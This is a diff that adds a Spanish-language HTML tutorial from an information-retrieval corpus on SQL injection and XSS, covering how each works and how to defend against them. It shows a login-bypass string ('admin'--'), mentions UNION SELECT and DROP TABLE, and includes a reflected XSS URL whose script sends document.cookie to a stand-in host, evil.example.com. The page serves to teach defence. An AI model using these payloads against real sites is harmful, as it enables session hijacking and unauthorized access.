@@ -1,0 +1,94 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>SQL Injection y XSS</title>
+  <meta name="description" content="Análisis técnico de las dos inyecciones más frecuentes en aplicaciones web: SQL Injection y cross-site scripting. Mecanismos, ejemplos y mitigaciones.">
+  <meta name="keywords" content="sql injection, xss, inyeccion, prepared statements, output encoding, csp, sanitizacion">
+  <meta name="document-id" content="D057">
+  <meta name="category-id" content="C08">
+</head>
+<body>
+<article id="D057">
+  <header>
+    <h1>SQL Injection y XSS</h1>
+    <p>Documento especializado dentro de la categoría <em>Seguridad web</em>. Examina dos inyecciones clásicas con ejemplos concretos y controles recomendados.</p>
+  </header>
+
+  <section>
+    <h2>La raíz común: datos interpretados como código</h2>
+    <p>SQL Injection y XSS comparten un mismo patrón: el sistema recibe datos que un usuario controla y los procesa en un contexto donde se interpretan como instrucciones. En SQL Injection el contexto es una consulta a la base de datos; en XSS el contexto es el documento HTML que se renderiza en el navegador de otra persona. La mitigación en ambos casos pasa por separar datos de código, no por "filtrar" palabras prohibidas.</p>
+  </section>
+
+  <section>
+    <h2>SQL Injection</h2>
+    <h3>Mecanismo</h3>
+    <p>Supongamos un endpoint de login que construye la consulta por concatenación:</p>
+    <pre><code>-- Consulta construida dinámicamente (INSEGURA)
+SELECT id, password_hash FROM users
+WHERE email = 'usuario@example.com'
+AND password_hash = 'hash-de-la-contraseña';</code></pre>
+    <p>Si el atacante introduce como email <code>admin'--</code>, la consulta resultante queda:</p>
+    <pre><code>SELECT id, password_hash FROM users
+WHERE email = 'admin'--' AND password_hash = '...';</code></pre>
+    <p>El comentario <code>--</code> trunca el resto de la condición y la autenticación puede tener éxito sin conocer la contraseña. Con UNION SELECT, el atacante puede leer otras tablas; con <code>; DROP TABLE</code>, si el motor lo permite, destruir datos.</p>
+
+    <h3>Mitigación: consultas parametrizadas</h3>
+    <p>La defensa principal es enviar la estructura de la consulta y los valores por canales separados. Cada driver de base de datos ofrece un mecanismo de <strong>prepared statements</strong> (consultas preparadas) o parámetros vinculados:</p>
+    <pre><code>// Node.js con el driver pg (PostgreSQL) — SEGURO
+const text = 'SELECT id, password_hash FROM users WHERE email = $1';
+const values = [email];
+const result = await client.query(text, values);
+// El driver codifica el valor; si contiene '--' se trata como texto literal.</code></pre>
+    <p>Si el motor no permite parametrizar una parte de la consulta (por ejemplo, el nombre de una columna en un ORDER BY dinámico), se debe validar contra una lista blanca explícita. Nunca se debe concatenar entrada del usuario en fragmentos estructurales de la consulta.</p>
+    <p>Defensas complementarias incluyen el principio de mínimo privilegio para la cuenta de base de datos de la aplicación (no usar <code>sa</code> ni <code>root</code>), la validación de tipos y longitudes en el borde, y el registro de errores sin exponerlos al cliente.</p>
+  </section>
+
+  <section>
+    <h2>Cross-Site Scripting (XSS)</h2>
+    <h3>Tipos</h3>
+    <p>El XSS ocurre cuando una aplicación inserta datos controlados por el atacante en el HTML que se envía a otro usuario, permitiendo que se ejecute JavaScript en el contexto de la víctima. Se distinguen tres variantes:</p>
+    <ul>
+      <li><strong>Reflejado</strong>: el payload viaja en la petición (parámetro de URL, campo de formulario) y la aplicación lo devuelve en la respuesta sin codificar. Requiere que la víctima haga clic en un enlace preparado.</li>
+      <li><strong>Almacenado</strong>: el payload se guarda en el servidor (comentario, nombre de perfil) y se sirve a todos los visitantes. Es el más peligroso porque no requiere interacción específica.</li>
+      <li><strong>Basado en DOM</strong>: el HTML inicial es benigno, pero el JavaScript de la propia aplicación toma datos del entorno (por ejemplo <code>location.hash</code>) y los escribe en el DOM usando propiedades como <code>innerHTML</code> sin saneamiento.</li>
+    </ul>
+
+    <h3>Ejemplo de inyección reflejada</h3>
+    <pre><code>&lt;!-- Servidor devuelve (INSEGURO) --&gt;
+&lt;p&gt;Bienvenido, &lt;%= req.query.name %&gt;&lt;/p&gt;
+
+&lt;!-- Petición del atacante --&gt;
+https://app.example.com/saludo?name=&lt;script&gt;fetch('https://evil.example.com/steal?c='+document.cookie)&lt;/script&gt;</code></pre>
+    <p>La víctima ejecuta el script al visitar la URL, que exfiltra sus cookies si no están marcadas como <code>HttpOnly</code>.</p>
+
+    <h3>Mitigación: codificación de salida y CSP</h3>
+    <p>La regla fundamental es <strong>codificar la salida en el contexto correcto</strong>. Codificar para HTML no es lo mismo que codificar para atributos, para JavaScript o para CSS. Los frameworks modernos (React, Vue, Angular, plantillas con autoescape) realizan esta codificación por defecto cuando se interpolan valores en texto, y es imprescindible no desactivar el autoescape salvo con datos de confianza explícitamente marcados.</p>
+    <p>Complementariamente, la <strong>Content Security Policy (CSP)</strong> instruye al navegador sobre qué orígenes de scripts, estilos e imágenes puede cargar. Una CSP estricta basada en nonces o hashes impide la ejecución de scripts inline inyectados, incluso si el atacante logra insertar HTML. CSP no sustituye a la codificación de salida, pero reduce el impacto de errores aislados.</p>
+    <pre><code>Content-Security-Policy: default-src 'self'; script-src 'self' 'nonce-abc123';</code></pre>
+    <p>Las cookies de sesión deben marcarse <code>HttpOnly</code> para que JavaScript inyectado no pueda leerlas, reduciendo el impacto de un XSS exitoso. También conviene usar <code>SameSite=Lax</code> o <code>Strict</code> para frenar la exfiltración entre sitios.</p>
+  </section>
+
+  <section>
+    <h2>Buenas prácticas transversales</h2>
+    <ul>
+      <li>Tratar toda entrada como no confiable, con independencia de su origen (cabeceras, formularios, APIs, archivos).</li>
+      <li>Preferir APIs que escapan por diseño (<code>textContent</code> en lugar de <code>innerHTML</code> cuando no se necesita HTML).</li>
+      <li>Usar bibliotecas de saneamiento de HTML (DOMPurify) cuando el HTML enriquecido sea un requisito del producto.</li>
+      <li>Revisar dependencias con herramientas de análisis de composición de software; muchas vulnerabilidades XSS provienen de componentes de terceros desactualizados.</li>
+      <li>No confiar en listas negras de palabras ("bloquear <code>&lt;script&gt;</code>"): eluden fácilmente y generan falsos positivos.</li>
+    </ul>
+  </section>
+
+  <section>
+    <h2>Relación con otros temas del corpus</h2>
+    <p>Ambas inyecciones son riesgos recurrentes del <a href="D055_owasp_vulnerabilidades.html">marco OWASP presentado en el documento guía</a>. La defensa contra SQL Injection se apoya en los fundamentos de bases de datos relacionales y SQL descritos en el corpus, y la defensa contra XSS se apoya en el modelo de seguridad del navegador tratado en <a href="D058_cors_csrf_seguridad_navegador.html">CORS, CSRF y seguridad del navegador</a>.</p>
+  </section>
+
+  <footer>
+    <p>Documento de la categoría <em>Seguridad web</em> del corpus de Recuperación de Información.</p>
+  </footer>
+</article>
+</body>
+</html>
